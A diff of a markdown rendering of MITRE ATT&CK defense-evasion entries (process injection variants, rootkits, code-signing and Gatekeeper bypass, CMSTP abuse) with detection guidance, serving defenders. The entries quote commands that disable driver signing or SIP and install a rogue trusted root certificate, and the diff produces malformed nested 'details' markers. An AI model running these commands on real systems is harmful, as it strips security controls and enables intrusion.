 >> Monitoring Windows API calls indicative of the various types of code injection may generate a significant amount of data and may not be directly useful for defense unless collected under specific circumstances for known bad sequences of calls, since benign use of API functions may be common and difficult to distinguish from malicious behavior. Windows API calls such as <code>SuspendThread</code>/<code>SetThreadContext</code>/<code>ResumeThread</code>, <code>QueueUserAPC</code>/<code>NtQueueApcThread</code>, and those that can be used to modify memory within another process, such as <code>VirtualAllocEx</code>/<code>WriteProcessMemory</code>, may be used for this technique.(Citation: Elastic Process Injection July 2017)
 >> 
 >> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5632,7 +5258,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1055.001 - Process Injection: Dynamic-link Library Injection</summary>
@@ -5650,7 +5275,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Another variation of this method, often referred to as Module Stomping/Overloading or DLL Hollowing, may be leveraged to conceal injected code within a process. This method involves loading a legitimate DLL into a remote process then manually overwriting the module's <code>AddressOfEntryPoint</code> before starting a new thread in the target process.(Citation: Module Stomping for Shellcode Injection) This variation allows attackers to hide malicious injected code by potentially backing its execution with a legitimate DLL file on disk.(Citation: Hiding Malicious Code with Module Stomping) 
 >> 
 >> Running code in the context of another process may allow access to the process's memory, system/network resources, and possibly elevated privileges. Execution via DLL injection may also evade detection from security products since the execution is masked under a legitimate process. 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -5660,8 +5284,7 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Monitor DLL/PE file events, specifically creation of these binary files as well as the loading of DLLs into processes. Look for DLLs that are not recognized or not normally loaded into a process. 
 >> 
 >> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5678,7 +5301,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1055.011 - Process Injection: Extra Window Memory Injection</summary>
@@ -5696,14 +5318,12 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Execution granted through EWM injection may allow access to both the target process's memory and possibly elevated privileges. Writing payloads to shared sections also avoids the use of highly monitored API calls such as <code>WriteProcessMemory</code> and <code>CreateRemoteThread</code>.(Citation: Elastic Process Injection July 2017) More sophisticated malware samples may also potentially bypass protection mechanisms such as data execution prevention (DEP) by triggering a combination of windows procedures and other system functions that will rewrite the malicious payload inside an executable portion of the target process.  (Citation: MalwareTech Power Loader Aug 2013) (Citation: WeLiveSecurity Gapz and Redyms Mar 2013)
 >> 
 >> Running code in the context of another process may allow access to the process's memory, system/network resources, and possibly elevated privileges. Execution via EWM injection may also evade detection from security products since the execution is masked under a legitimate process. 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Monitor for API calls related to enumerating and manipulating EWM such as GetWindowLong (Citation: Microsoft GetWindowLong function) and SetWindowLong (Citation: Microsoft SetWindowLong function). Malware associated with this technique have also used SendNotifyMessage (Citation: Microsoft SendNotifyMessage function) to trigger the associated window procedure and eventual malicious injection. (Citation: Elastic Process Injection July 2017)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5716,7 +5336,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1055.015 - Process Injection: ListPlanting</summary>
@@ -5734,7 +5353,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Some variations of ListPlanting may allocate memory in the target process but then use window messages to copy the payload, to avoid the use of the highly monitored <code>WriteProcessMemory</code> function. For example, an adversary can use the <code>PostMessage</code> and/or <code>SendMessage</code> API functions to send <code>LVM_SETITEMPOSITION</code> and <code>LVM_GETITEMPOSITION</code> messages, effectively copying a payload 2 bytes at a time to the allocated memory.(Citation: ESET InvisiMole June 2020) 
 >> 
 >> Finally, the payload is triggered by sending the <code>LVM_SORTITEMS</code> message to the <code>SysListView32</code> child of the process window, with the payload within the newly allocated buffer passed and executed as the <code>ListView_SortItems</code> callback.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -5744,8 +5362,7 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Consider monitoring for excessive use of <code>SendMessage</code> and/or <code>PostMessage</code> API functions with <code>LVM_SETITEMPOSITION</code> and/or <code>LVM_GETITEMPOSITION</code> arguments.
 >> 
 >> Analyze process behavior to determine if a process is performing unusual actions, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5759,7 +5376,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1055.002 - Process Injection: Portable Executable Injection</summary>
@@ -5773,7 +5389,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> PE injection is commonly performed by copying code (perhaps without a file on disk) into the virtual address space of the target process before invoking it via a new thread. The write can be performed with native Windows API calls such as <code>VirtualAllocEx</code> and <code>WriteProcessMemory</code>, then invoked with <code>CreateRemoteThread</code> or additional code (ex: shellcode). The displacement of the injected code does introduce the additional requirement for functionality to remap memory references. (Citation: Elastic Process Injection July 2017) 
 >> 
 >> Running code in the context of another process may allow access to the process's memory, system/network resources, and possibly elevated privileges. Execution via PE injection may also evade detection from security products since the execution is masked under a legitimate process. 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -5781,8 +5396,7 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Monitoring Windows API calls indicative of the various types of code injection may generate a significant amount of data and may not be directly useful for defense unless collected under specific circumstances for known bad sequences of calls, since benign use of API functions may be common and difficult to distinguish from malicious behavior. Windows API calls such as <code>CreateRemoteThread</code> and those that can be used to modify memory within another process, such as <code>VirtualAllocEx</code>/<code>WriteProcessMemory</code>, may be used for this technique.(Citation: Elastic Process Injection July 2017)
 >> 
 >> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5797,7 +5411,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1055.009 - Process Injection: Proc Memory</summary>
@@ -5813,7 +5426,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Other techniques such as [Dynamic Linker Hijacking](https://attack.mitre.org/techniques/T1574/006) may be used to populate a target process with more available gadgets. Similar to [Process Hollowing](https://attack.mitre.org/techniques/T1055/012), proc memory injection may target child processes (such as a backgrounded copy of sleep).(Citation: GDS Linux Injection) 
 >> 
 >> Running code in the context of another process may allow access to the process's memory, system/network resources, and possibly elevated privileges. Execution via proc memory injection may also evade detection from security products since the execution is masked under a legitimate process. 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -5821,8 +5433,7 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> File system monitoring can determine if /proc files are being modified. Users should not have permission to modify these in most cases. 
 >> 
 >> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5835,7 +5446,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1055.013 - Process Injection: Process Doppelgänging</summary>
@@ -5860,7 +5470,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> * Animate – Create a process from the tainted section of memory and initiate execution.
 >> 
 >> This behavior will likely not result in elevated privileges since the injected process was spawned from (and thus inherits the security context) of the injecting process. However, execution via process doppelgänging may evade detection from security products since the execution is masked under a legitimate process. 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -5870,8 +5479,7 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Scan file objects reported during the PsSetCreateProcessNotifyRoutine, (Citation: Microsoft PsSetCreateProcessNotifyRoutine routine) which triggers a callback whenever a process is created or deleted, specifically looking for file objects with enabled write access. (Citation: BlackHat Process Doppelgänging Dec 2017) Also consider comparing file objects loaded in memory to the corresponding file on disk. (Citation: hasherezade Process Doppelgänging Dec 2017)
 >> 
 >> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5885,7 +5493,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1055.012 - Process Injection: Process Hollowing</summary>
@@ -5899,7 +5506,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Process hollowing is commonly performed by creating a process in a suspended state then unmapping/hollowing its memory, which can then be replaced with malicious code. A victim process can be created with native Windows API calls such as <code>CreateProcess</code>, which includes a flag to suspend the processes primary thread. At this point the process can be unmapped using APIs calls such as <code>ZwUnmapViewOfSection</code> or <code>NtUnmapViewOfSection</code>  before being written to, realigned to the injected code, and resumed via <code>VirtualAllocEx</code>, <code>WriteProcessMemory</code>, <code>SetThreadContext</code>, then <code>ResumeThread</code> respectively.(Citation: Leitch Hollowing)(Citation: Elastic Process Injection July 2017)
 >> 
 >> This is very similar to [Thread Local Storage](https://attack.mitre.org/techniques/T1055/005) but creates a new process rather than targeting an existing process. This behavior will likely not result in elevated privileges since the injected process was spawned from (and thus inherits the security context) of the injecting process. However, execution via process hollowing may also evade detection from security products since the execution is masked under a legitimate process. 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -5909,8 +5515,7 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Processing hollowing commonly involves spawning an otherwise benign victim process. Consider correlating detections of processes created in a suspended state (ex: through API flags or process’ thread metadata) with other malicious activity such as attempts to modify a process' memory, especially by its parent process, or other abnormal process behavior.(Citation: Nviso Spoof Command Line 2020)(Citation: Mandiant Endpoint Evading 2019)
 >> 
 >> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5926,7 +5531,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1055.008 - Process Injection: Ptrace System Calls</summary>
@@ -5942,7 +5546,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Ptrace system call injection may not be possible targeting processes that are non-child processes and/or have higher-privileges.(Citation: BH Linux Inject) 
 >> 
 >> Running code in the context of another process may allow access to the process's memory, system/network resources, and possibly elevated privileges. Execution via ptrace system call injection may also evade detection from security products since the execution is masked under a legitimate process. 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -5950,8 +5553,7 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Monitoring for Linux specific calls such as the ptrace system call should not generate large amounts of data due to their specialized nature, and can be a very effective method to detect some of the common process injection methods.(Citation: ArtOfMemoryForensics)  (Citation: GNU Acct)  (Citation: RHEL auditd)  (Citation: Chokepoint preload rootkits) 
 >> 
 >> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -5966,7 +5568,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1055.003 - Process Injection: Thread Execution Hijacking</summary>
@@ -5982,7 +5583,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> This is very similar to [Process Hollowing](https://attack.mitre.org/techniques/T1055/012) but targets an existing process rather than creating a process in a suspended state.  
 >> 
 >> Running code in the context of another process may allow access to the process's memory, system/network resources, and possibly elevated privileges. Execution via Thread Execution Hijacking may also evade detection from security products since the execution is masked under a legitimate process. 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -5990,8 +5590,7 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Monitoring Windows API calls indicative of the various types of code injection may generate a significant amount of data and may not be directly useful for defense unless collected under specific circumstances for known bad sequences of calls, since benign use of API functions may be common and difficult to distinguish from malicious behavior. Windows API calls such as <code>CreateRemoteThread</code>, <code>SuspendThread</code>/<code>SetThreadContext</code>/<code>ResumeThread</code>, and those that can be used to modify memory within another process, such as <code>VirtualAllocEx</code>/<code>WriteProcessMemory</code>, may be used for this technique.(Citation: Elastic Process Injection July 2017)
 >> 
 >> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6006,7 +5605,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1055.005 - Process Injection: Thread Local Storage</summary>
@@ -6020,7 +5618,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> TLS callback injection involves manipulating pointers inside a portable executable (PE) to redirect a process to malicious code before reaching the code's legitimate entry point. TLS callbacks are normally used by the OS to setup and/or cleanup data used by threads. Manipulating TLS callbacks may be performed by allocating and writing to specific offsets within a process’ memory space using other [Process Injection](https://attack.mitre.org/techniques/T1055) techniques such as [Process Hollowing](https://attack.mitre.org/techniques/T1055/012).(Citation: FireEye TLS Nov 2017)
 >> 
 >> Running code in the context of another process may allow access to the process's memory, system/network resources, and possibly elevated privileges. Execution via TLS callback injection may also evade detection from security products since the execution is masked under a legitimate process. 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -6028,8 +5625,7 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Monitoring Windows API calls indicative of the various types of code injection may generate a significant amount of data and may not be directly useful for defense unless collected under specific circumstances for known bad sequences of calls, since benign use of API functions may be common and difficult to distinguish from malicious behavior. Windows API calls such as <code>CreateRemoteThread</code>, <code>SuspendThread</code>/<code>SetThreadContext</code>/<code>ResumeThread</code>, and those that can be used to modify memory within another process, such as <code>VirtualAllocEx</code>/<code>WriteProcessMemory</code>, may be used for this technique.(Citation: Elastic Process Injection July 2017)
 >> 
 >> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6044,7 +5640,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1055.014 - Process Injection: VDSO Hijacking</summary>
@@ -6058,7 +5653,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> VDSO hijacking involves redirecting calls to dynamically linked shared libraries. Memory protections may prevent writing executable code to a process via [Ptrace System Calls](https://attack.mitre.org/techniques/T1055/008). However, an adversary may hijack the syscall interface code stubs mapped into a process from the vdso shared object to execute syscalls to open and map a malicious shared object. This code can then be invoked by redirecting the execution flow of the process via patched memory address references stored in a process' global offset table (which store absolute addresses of mapped library functions).(Citation: ELF Injection May 2009)(Citation: Backtrace VDSO)(Citation: VDSO Aug 2005)(Citation: Syscall 2014)
 >> 
 >> Running code in the context of another process may allow access to the process's memory, system/network resources, and possibly elevated privileges. Execution via VDSO hijacking may also evade detection from security products since the execution is masked under a legitimate process.  
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -6066,8 +5660,7 @@ Analyze process behavior to determine if a process is performing actions it usua
 >> Monitor for malicious usage of system calls, such as ptrace and mmap, that can be used to attach to, manipulate memory, then redirect a processes' execution path. Monitoring for Linux specific calls such as the ptrace system call should not generate large amounts of data due to their specialized nature, and can be a very effective method to detect some of the common process injection methods.(Citation: ArtOfMemoryForensics)(Citation: GNU Acct)(Citation: RHEL auditd)(Citation: Chokepoint preload rootkits) 
 >> 
 >> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6081,7 +5674,6 @@ Analyze process behavior to determine if a process is performing actions it usua
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -6107,7 +5699,6 @@ Monitor for code artifacts associated with reflectively loading code, such as th
 Monitor for artifacts of abnormal process execution. For example, a common signature related to reflective code loading on Windows is mechanisms related to the .NET Common Language Runtime (CLR) -- such as mscor.dll, mscoree.dll, and clr.dll -- loading into abnormal processes (such as notepad.exe). Similarly, AMSI / ETW traces can be used to identify signs of arbitrary code execution from within the memory of potentially compromised processes.(Citation: MDSec Detecting DOTNET)(Citation: Introducing Donut)
 
 Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious actions that could relate to post-compromise behavior. 
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -6149,7 +5740,6 @@ Leverage AD directory synchronization (DirSync) to monitor changes to directory 
 Baseline and periodically analyze the Configuration partition of the AD schema and alert on creation of nTDSDSA objects. (Citation: DCShadow Blog)
 
 Investigate usage of Kerberos Service Principal Names (SPNs), especially those associated with services (beginning with “GC/”) by computers not present in the DC organizational unit (OU). The SPN associated with the Directory Replication Service (DRS) Remote Protocol interface (GUID E3514235–4B06–11D1-AB04–00C04FC2DCD2) can be set without logging. (Citation: ADDSecurity DCShadow Feb 2018) A rogue DC must authenticate as a service using these two SPNs for the replication process to successfully complete.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -6184,7 +5774,6 @@ Rootkits or rootkit enabling functionality may reside at the user or kernel leve
 <details><summary>Detection</summary>
 
 Some rootkit protections may be built into anti-virus or operating system software. There are dedicated rootkit detection tools that look for specific types of rootkit behavior. Monitor for the existence of unrecognized DLLs, devices, services, and changes to the MBR. (Citation: Wikipedia Rootkit)
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -6222,7 +5811,6 @@ Collect and analyze signing certificate metadata on software that executes withi
 Analyze Autoruns data for oddities and anomalies, specifically malicious files attempting persistent execution by hiding within auto-starting locations. Autoruns will hide entries signed by Microsoft or Windows by default, so ensure "Hide Microsoft Entries" and "Hide Windows Entries" are both deselected.(Citation: SpectorOps Subverting Trust Sept 2017) 
 
 Monitor and investigate attempts to modify extended file attributes with utilities such as <code>xattr</code>. Built-in system utilities may generate high false positive alerts, so compare against baseline knowledge for how systems are typically used and correlate modification events with other indications of malicious activity where possible. 
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -6254,14 +5842,12 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >> Code signing to verify software on first run can be used on modern Windows and macOS systems. It is not used on Linux due to the decentralized nature of the platform. (Citation: Wikipedia Code Signing)(Citation: EclecticLightChecksonEXECodeSigning)
 >> 
 >> Code signing certificates may be used to bypass security policies that require signed code to execute on a system. 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Collect and analyze signing certificate metadata on software that executes within the environment to look for unusual certificate characteristics and outliers.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6274,7 +5860,6 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1553.006 - Subvert Trust Controls: Code Signing Policy Modification</summary>
@@ -6290,14 +5875,12 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >> Adversaries may modify code signing policies in a number of ways, including through use of command-line or GUI utilities, [Modify Registry](https://attack.mitre.org/techniques/T1112), rebooting the computer in a debug/recovery mode, or by altering the value of variables in kernel memory.(Citation: Microsoft TESTSIGNING Feb 2021)(Citation: Apple Disable SIP)(Citation: FireEye HIKIT Rootkit Part 2)(Citation: GitHub Turla Driver Loader) Examples of commands that can modify the code signing policy of a system include <code>bcdedit.exe -set TESTSIGNING ON</code> on Windows and <code>csrutil disable</code> on macOS.(Citation: Microsoft TESTSIGNING Feb 2021)(Citation: Apple Disable SIP) Depending on the implementation, successful modification of a signing policy may require reboot of the compromised system. Additionally, some implementations can introduce visible artifacts for the user (ex: a watermark in the corner of the screen stating the system is in Test Mode). Adversaries may attempt to remove such artifacts.(Citation: F-Secure BlackEnergy 2014)
 >> 
 >> To gain access to kernel memory to modify variables related to signature checks, such as modifying <code>g_CiOptions</code> to disable Driver Signature Enforcement, adversaries may conduct [Exploitation for Privilege Escalation](https://attack.mitre.org/techniques/T1068) using a signed, but vulnerable driver.(Citation: Unit42 AcidBox June 2020)(Citation: GitHub Turla Driver Loader)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Monitor processes and command-line arguments for actions that could be taken to modify the code signing policy of a system, such as <code>bcdedit.exe -set TESTSIGNING ON</code>.(Citation: Microsoft TESTSIGNING Feb 2021) Consider monitoring for modifications made to Registry keys associated with code signing policies, such as <code>HKCU\Software\Policies\Microsoft\Windows NT\Driver Signing</code>. Modifications to the code signing policy of a system are likely to be rare.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6312,7 +5895,6 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1553.001 - Subvert Trust Controls: Gatekeeper Bypass</summary>
@@ -6336,7 +5918,6 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >> Adversaries can subvert one or multiple security controls within Gatekeeper checks through logic errors (e.g. [Exploitation for Defense Evasion](https://attack.mitre.org/techniques/T1211)), unchecked file types, and external libraries. For example, prior to macOS 13 Ventura, code signing and notarization checks were only conducted on first launch, allowing adversaries to write malicious executables to previously opened applications in order to bypass Gatekeeper security checks.(Citation: theevilbit gatekeeper bypass 2021)(Citation: Application Bundle Manipulation Brandon Dalton)
 >> 
 >> Applications and files loaded onto the system from a USB flash drive, optical disk, external hard drive, from a drive shared over the local network, or using the curl command may not set the quarantine flag. Additionally, it is possible to avoid setting the quarantine flag using [Drive-by Compromise](https://attack.mitre.org/techniques/T1189).
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -6346,8 +5927,7 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >> Review <code>false</code> values under the <code>LSFileQuarantineEnabled</code> entry in an application's <code>Info.plist</code> file (required by every application). <code>false</code> under <code>LSFileQuarantineEnabled</code> indicates that an application does not use the quarantine flag. Unsandboxed applications with an unspecified <code>LSFileQuarantineEnabled</code> entry will default to not setting the quarantine flag. 
 >> 
 >> QuarantineEvents is a SQLite database containing a list of all files assigned the <code>com.apple.quarantine</code> attribute, located at <code>~/Library/Preferences/com.apple.LaunchServices.QuarantineEventsV2</code>. Each event contains the corresponding UUID, timestamp, application, Gatekeeper score, and decision if it was allowed.(Citation: TheEclecticLightCompany Quarantine and the flag)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6363,7 +5943,6 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1553.004 - Subvert Trust Controls: Install Root Certificate</summary>
@@ -6381,7 +5960,6 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >> Root certificates (and their associated chains) can also be cloned and reinstalled. Cloned certificate chains will carry many of the same metadata characteristics of the source and can be used to sign malicious code that may then bypass signature validation tools (ex: Sysinternals, antivirus, etc.) used to block execution and/or uncover artifacts of Persistence.(Citation: SpectorOps Code Signing Dec 2017)
 >> 
 >> In macOS, the Ay MaMi malware uses <code>/usr/bin/security add-trusted-cert -d -r trustRoot -k /Library/Keychains/System.keychain /path/to/malicious/cert</code> to install a malicious certificate as a trusted root certificate into the system keychain.(Citation: objective-see ay mami 2018)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -6398,8 +5976,7 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >> * A43489159A520F0D93D032CCAF37E7FE20A8B419
 >> * BE36A4562FB2EE05DBB3D32323ADF445084ED656
 >> * CDD4EEAE6000AC7F40C3802C171E30148030C072
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6415,7 +5992,6 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1553.005 - Subvert Trust Controls: Mark-of-the-Web Bypass</summary>
@@ -6427,14 +6003,12 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >> Adversaries may abuse specific file formats to subvert Mark-of-the-Web (MOTW) controls. In Windows, when files are downloaded from the Internet, they are tagged with a hidden NTFS Alternate Data Stream (ADS) named <code>Zone.Identifier</code> with a specific value known as the MOTW.(Citation: Microsoft Zone.Identifier 2020) Files that are tagged with MOTW are protected and cannot perform certain actions. For example, starting in MS Office 10, if a MS Office file has the MOTW, it will open in Protected View. Executables tagged with the MOTW will be processed by Windows Defender SmartScreen that compares files with an allowlist of well-known executables. If the file is not known/trusted, SmartScreen will prevent the execution and warn the user not to run it.(Citation: Beek Use of VHD Dec 2020)(Citation: Outflank MotW 2020)(Citation: Intezer Russian APT Dec 2020)
 >> 
 >> Adversaries may abuse container files such as compressed/archive (.arj, .gzip) and/or disk image (.iso, .vhd) file formats to deliver malicious payloads that may not be tagged with MOTW. Container files downloaded from the Internet will be marked with MOTW but the files within may not inherit the MOTW after the container files are extracted and/or mounted. MOTW is a NTFS feature and many container files do not support NTFS alternative data streams. After a container file is extracted and/or mounted, the files contained within them may be treated as local files on disk and run without protections.(Citation: Beek Use of VHD Dec 2020)(Citation: Outflank MotW 2020)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Monitor compressed/archive and image files downloaded from the Internet as the contents may not be tagged with the MOTW. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities.(Citation: Disable automount for ISO)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6448,7 +6022,6 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1553.003 - Subvert Trust Controls: SIP and Trust Provider Hijacking</summary>
@@ -6469,7 +6042,6 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >> * **Note:** The above hijacks are also possible without modifying the Registry via [DLL](https://attack.mitre.org/techniques/T1574/001) search order hijacking.
 >> 
 >> Hijacking SIP or trust provider components can also enable persistent code execution, since these malicious components may be invoked by any application that performs code signing or signature validation. (Citation: SpectorOps Subverting Trust Sept 2017)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -6488,8 +6060,7 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >> **Note:** As part of this technique, adversaries may attempt to manually edit these Registry keys (ex: Regedit) or utilize the legitimate registration process using [Regsvr32](https://attack.mitre.org/techniques/T1218/010). (Citation: SpectorOps Subverting Trust Sept 2017)
 >> 
 >> Analyze Autoruns data for oddities and anomalies, specifically malicious files attempting persistent execution by hiding within auto-starting locations. Autoruns will hide entries signed by Microsoft or Windows by default, so ensure “Hide Microsoft Entries” and “Hide Windows Entries” are both deselected. (Citation: SpectorOps Subverting Trust Sept 2017)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6504,7 +6075,6 @@ Monitor and investigate attempts to modify extended file attributes with utiliti
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -6526,7 +6096,6 @@ Similarly, on Linux systems adversaries may abuse trusted binaries such as <code
 Monitor processes and command-line parameters for signed binaries that may be used to proxy execution of malicious files. Compare recent invocations of signed binaries that may be used to proxy execution with prior history of known good arguments and loaded files to determine anomalous and potentially adversarial activity. Legitimate programs used in suspicious ways, like msiexec.exe downloading an MSI file from the Internet, may be indicative of an intrusion. Correlate activity with other suspicious behavior to reduce false positives that may be due to normal benign use by users and administrators.
 
 Monitor for file activity (creations, downloads, modifications, etc.), especially for file types that are not typical within an environment and may be indicative of adversary activity.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -6558,7 +6127,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Adversaries may supply CMSTP.exe with INF files infected with malicious commands. (Citation: Twitter CMSTP Usage Jan 2018) Similar to [Regsvr32](https://attack.mitre.org/techniques/T1218/010) / ”Squiblydoo”, CMSTP.exe may be abused to load and execute DLLs (Citation: MSitPros CMSTP Aug 2017)  and/or COM scriptlets (SCT) from remote servers. (Citation: Twitter CMSTP Jan 2018) (Citation: GitHub Ultimate AppLocker Bypass List) (Citation: Endurant CMSTP July 2018) This execution may also bypass AppLocker and other application control defenses since CMSTP.exe is a legitimate binary that may be signed by Microsoft.
 >> 
 >> CMSTP.exe can also be abused to [Bypass User Account Control](https://attack.mitre.org/techniques/T1548/002) and execute arbitrary commands from a malicious INF through an auto-elevated COM interface. (Citation: MSitPros CMSTP Aug 2017) (Citation: GitHub Ultimate AppLocker Bypass List) (Citation: Endurant CMSTP July 2018)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -6569,8 +6137,7 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> 
 >> * To detect loading and execution of local/remote payloads - Event 1 (Process creation) where ParentImage contains CMSTP.exe and/or Event 3 (Network connection) where Image contains CMSTP.exe and DestinationIP is external.
